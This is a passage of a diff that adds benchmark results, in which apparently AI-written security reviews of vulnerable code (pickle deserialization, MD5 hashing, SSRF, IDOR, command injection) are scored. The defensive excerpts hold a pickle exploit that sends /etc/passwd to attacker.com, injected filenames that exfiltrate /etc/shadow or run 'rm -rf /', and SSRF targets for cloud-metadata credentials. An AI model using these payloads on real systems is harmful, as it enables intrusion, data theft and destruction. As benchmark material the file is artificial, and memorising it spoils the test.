+            "response_excerpt": "# Security Review: Session Restore Endpoint\n\n## Critical Vulnerabilities\n\n### 1. Insecure Deserialization \u2014 `pickle.loads()` on User Input (CWE-502)\n\n**Severity: CRITICAL**\n\nThis is the most dangerous issue in the code. `pickle.loads()` executes arbitrary Python code embedded in the serialized object. An attacker can craft a malicious pickle payload that runs system commands, exfiltrates data, or takes over the server.\n\n**Attack example:**\n```python\nimport pickle, os, base64\n\nclass Exploit:\n    def __reduce__(self):\n        return (os.system, ('curl http://attacker.com/exfil?data=$(cat /etc/passwd)',))\n\npayload = base64.b64encode(pickle.dumps(Exploit()))\n# POST /session/restore with state=<payload>\n```\n\n**Fix:** Never use `pickle` on untrusted input. Replace with a safe serialization format:\n\n```python\nimport json\nimport base64\n\n@app.route('/session/restore', methods=['POST'])\ndef restore_session():\n    encoded_state = request.form.get('state')\n    if not encoded_state:\n        return {\"error\": \"Missing state parameter\"}, 400\n    try:\n        raw = base64.b64decode(encoded_state)\n        session_obj = json.loads(raw)  # Safe: no code execution\n    except (ValueError, base64.binascii.Error) as e:\n        return {\"error\": \"Invalid state\"}, 400\n\n    if not isinstance(session_obj, dict):\n        return {\"error\": \"Invalid state format\"}, 400\n\n    return {\"user\": session_obj.get(\"user\"), \"restored\": True}\n```\n\nIf you *must* use pickle (e.g., for complex objects), use a **signed** token so tampering is detectable:\n\n```python\nimport itsdangerous\nimport pickle\n\nserializer = itsdangerous.Signer(secret_key=app.config['SECRET_KEY'])\n\n# Encoding (server-side only):\ntoken = serializer.sign(pickle.dumps(session_obj))\n\n# Decoding:\nraw = serializer.unsign(token)  # Raises BadSignature if tampered\nsession_obj = pickle.loads(raw)\n```\n\n---\n\n### 2. Missing Authentication / Authorization (CWE-287)\n\n**Severity: HIGH**\n\nThe endpoint has no check on *who* is making the request. Any unauthen... [truncated]"
+          }
+        },
+        {
+          "id": "05-weak-crypto-hash",
+          "passed": true,
+          "elapsed_s": 17.8,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-weak-crypto-hash",
+            "category": "security-review",
+            "response_length": 5706,
+            "response_excerpt": "# Security Review: `UserRegistrationService`\n\n## Critical Vulnerabilities\n\n### 1. Use of MD5 for Password Hashing (CWE-327)\n\n**Severity: Critical**\n\nMD5 is cryptographically broken. It is extremely fast (~billions of hashes/sec on modern GPUs), making it trivially susceptible to:\n- Brute-force attacks\n- Rainbow table lookups\n- Collision attacks\n\n**Fix:** Use a purpose-built password hashing algorithm with a high work factor:\n\n```java\nimport org.springframework.security.crypto.bcrypt.BCryptPasswordEncoder;\n\nprivate final BCryptPasswordEncoder passwordEncoder = new BCryptPasswordEncoder(12);\n\nString hashedPassword = passwordEncoder.encode(plainPassword);\n```\n\nAlternatives: `Argon2PasswordEncoder`, `SCryptPasswordEncoder`, or `PBKDF2PasswordEncoder` (all available in Spring Security).\n\n---\n\n### 2. No Salt (CWE-759)\n\n**Severity: Critical**\n\nThe code hashes the raw password with no salt. Two users with the same password produce identical hashes, enabling:\n- Precomputed rainbow table attacks\n- Identification of users sharing a password\n\n**Fix:** Algorithms like BCrypt, Argon2, and scrypt generate and embed a random salt automatically. If using PBKDF2 manually, generate a salt with `SecureRandom`:\n\n```java\nbyte[] salt = new byte[16];\nnew SecureRandom().nextBytes(salt);\n// Then use PBKDF2 with the salt\n```\n\n---\n\n## High-Severity Issues\n\n### 3. No Input Validation (CWE-20)\n\n**Severity: High**\n\n`username` and `plainPassword` are used without any null checks, length limits, or character restrictions. This can lead to:\n- `NullPointerException` on `.getBytes()`\n- Denial of service via extremely long strings\n- Injection into downstream systems (e.g., LDAP, SQL)\n\n**Fix:**\n\n```java\nif (username == null || username.isBlank() || username.length() > 64) {\n    throw new IllegalArgumentException(\"Invalid username\");\n}\nif (plainPassword == null || plainPassword.length() < 8 || plainPassword.length() > 128) {\n    throw new IllegalArgumentException(\"Password must be 8-128 characters\");\n}\n`... [truncated]"
+          }
+        },
+        {
+          "id": "06-ssrf",
+          "passed": true,
+          "elapsed_s": 22.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-ssrf",
+            "category": "security-review",
+            "response_length": 6631,
+            "response_excerpt": "# Security Review: `/fetch-preview` Endpoint\n\n## Critical Vulnerabilities\n\n### 1. Server-Side Request Forgery (SSRF) \u2014 **CRITICAL**\n\nThe most severe issue. The endpoint fetches **any** URL the user supplies, with no validation of the target host, IP range, or scheme. An attacker can:\n\n- **Access cloud metadata endpoints:** `http://169.254.169.254/latest/meta-data/iam/security-credentials/` (AWS), `http://metadata.google.internal/` (GCP), etc., to steal IAM credentials.\n- **Reach internal services:** `http://localhost:6379` (Redis), `http://127.0.0.1:9200` (Elasticsearch), `http://internal-api.corp.local/admin`.\n- **Scan internal networks:** enumerate open ports and services behind the firewall.\n- **Exploit `file://` or other schemes:** depending on the `requests` version, `file:///etc/passwd` may be readable.\n\n**Fix:** Validate the resolved IP address against a blocklist of private/reserved ranges *after* DNS resolution, and restrict allowed schemes.\n\n```python\nimport ipaddress\nfrom urllib.parse import urlparse\n\nBLOCKED_SCHEMES = {'file', 'gopher', 'dict', 'ftp', 'sftp'}\nBLOCKED_NETWORKS = [\n    ipaddress.ip_network('127.0.0.0/8'),\n    ipaddress.ip_network('10.0.0.0/8'),\n    ipaddress.ip_network('172.16.0.0/12'),\n    ipaddress.ip_network('192.168.0.0/16'),\n    ipaddress.ip_network('169.254.0.0/16'),   # link-local / cloud metadata\n    ipaddress.ip_network('::1/128'),\n    ipaddress.ip_network('fc00::/7'),\n    ipaddress.ip_network('fe80::/10'),\n]\n\ndef is_safe_url(url: str) -> bool:\n    parsed = urlparse(url)\n    if parsed.scheme not in ('http', 'https'):\n        return False\n    # Resolve DNS and check the *final* IP (defeats DNS rebinding partially)\n    try:\n        ip = ipaddress.ip_address(socket.gethostbyname(parsed.hostname))\n    except (socket.gaierror, ValueError):\n        return False\n    return not any(ip in net for net in BLOCKED_NETWORKS)\n```\n\n> \u26a0\ufe0f **DNS rebinding caveat:** resolving once and then connecting can still race. Use a custom `requests` adapter o... [truncated]"
+          }
+        },
+        {
+          "id": "07-broken-access-control",
+          "passed": true,
+          "elapsed_s": 21.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-broken-access-control",
+            "category": "security-review",
+            "response_length": 6612,
+            "response_excerpt": "# Security Review: `GET /api/invoices/{invoiceId}`\n\n## Summary\n\nThe endpoint suffers from a **critical Broken Access Control (IDOR)** vulnerability, along with several supporting weaknesses. Authentication alone is not authorization \u2014 the code never verifies that the requesting user is *entitled* to view the specific invoice.\n\n---\n\n## Vulnerability 1 \u2014 Insecure Direct Object Reference (IDOR) / Broken Access Control\n\n**CWE-639 | OWASP A01:2021 \u2013 Broken Access Control**\n\n**Severity: Critical**\n\n### The Problem\n\n```java\n@GetMapping(\"/{invoiceId}\")\npublic ResponseEntity<Invoice> getInvoice(@PathVariable Long invoiceId) {\n    Invoice invoice = invoiceRepository.findById(invoiceId)\n            .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));\n    return ResponseEntity.ok(invoice);\n}\n```\n\nAny authenticated user can supply **any** `invoiceId` in the URL and retrieve that invoice. There is no check that the invoice belongs to the caller, nor any role/permission gate. An attacker simply changes the number in the URL:\n\n```\nGET /api/invoices/1   \u2192  Alice's invoice\nGET /api/invoices/2   \u2192  Bob's invoice\nGET /api/invoices/3   \u2192  Corp's confidential invoice\n```\n\n### The Fix\n\nEnforce **object-level authorization** \u2014 verify the authenticated user owns (or is permitted to view) the resource:\n\n```java\n@GetMapping(\"/{invoiceId}\")\npublic ResponseEntity<Invoice> getInvoice(\n        @PathVariable Long invoiceId,\n        @AuthenticationPrincipal AppUser currentUser) {\n\n    Invoice invoice = invoiceRepository.findById(invoiceId)\n            .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));\n\n    // Ownership / permission check\n    if (!invoice.getOwnerId().equals(currentUser.getId())) {\n        throw new ResponseStatusException(HttpStatus.FORBIDDEN,\n                \"You do not have access to this invoice.\");\n    }\n\n    return ResponseEntity.ok(invoice);\n}\n```\n\nOr, for more complex permission models, delegate to a service layer:\n\n```java\nInvoice invoi... [truncated]"
+          }
+        },
+        {
+          "id": "08-command-injection",
+          "passed": true,
+          "elapsed_s": 22.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-command-injection",
+            "category": "security-review",
+            "response_length": 7236,
+            "response_excerpt": "# Security Review: Flask PDF Conversion Endpoint\n\n## 1. Command Injection (Critical)\n\n**Location:** Line constructing `cmd` and the `subprocess.run(..., shell=True)` call.\n\n**Problem:** The user-supplied `filename` is interpolated directly into a shell command string executed with `shell=True`. An attacker can break out of the intended command:\n\n```\nfilename = \"report.txt; curl http://attacker.com/$(cat /etc/shadow)\"\nfilename = \"report.txt && rm -rf /\"\nfilename = \"report.txt; id > /tmp/pwned\"\n```\n\n**Fix:** Never use `shell=True` with user input. Pass arguments as a list:\n\n```python\nsubprocess.run(\n    [\"libreoffice\", \"--headless\", \"--convert-to\", \"pdf\",\n     \"--outdir\", \"/tmp/converted\",\n     f\"/tmp/uploads/{filename}\"],\n    check=True\n)\n```\n\nEven better, validate `filename` first (see #2) so the path is guaranteed safe.\n\n---\n\n## 2. Path Traversal (High)\n\n**Location:** `/tmp/uploads/{filename}` and `/tmp/converted/{pdf_name}`.\n\n**Problem:** `filename` is never sanitized. An attacker can supply:\n\n```\nfilename = \"../../etc/passwd\"\nfilename = \"../../tmp/converted/other_user.pdf\"\n```\n\nThis allows reading arbitrary files on the system or overwriting another user's output.\n\n**Fix:** Validate the filename against a strict allowlist pattern and resolve the final path to confirm it stays within the expected directory:\n\n```python\nimport os, re\n\nSAFE_NAME_RE = re.compile(r'^[A-Za-z0-9_\\-]+\\.[a-zA-Z0-9]{1,5}$')\n\ndef safe_filename(raw: str) -> str:\n    if not SAFE_NAME_RE.match(raw):\n        abort(400, \"Invalid filename\")\n    # Belt-and-suspenders: resolve and confirm containment\n    resolved = os.path.realpath(os.path.join(\"/tmp/uploads\", raw))\n    if not resolved.startswith(\"/tmp/uploads/\"):\n        abort(400, \"Invalid filename\")\n    return raw\n```\n\n---\n\n## 3. Missing Authentication / Authorization (High)\n\n**Problem:** The `/convert` route is completely unauthenticated. Any network-reachable client can invoke it, consume CPU (LibreOffice is heavy), and access files belonging t... [truncated]"
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    },
+    {
+      "category": "long-context",
+      "n_pass": 0,
+      "n_total": 0,
+      "wall_s": 0.10713768005371094,
+      "returncode": 1,
+      "timed_out": false,
+      "tasks": [],
+      "artifact_count": 0,
+      "logs": []
+    }
+  ]
+}
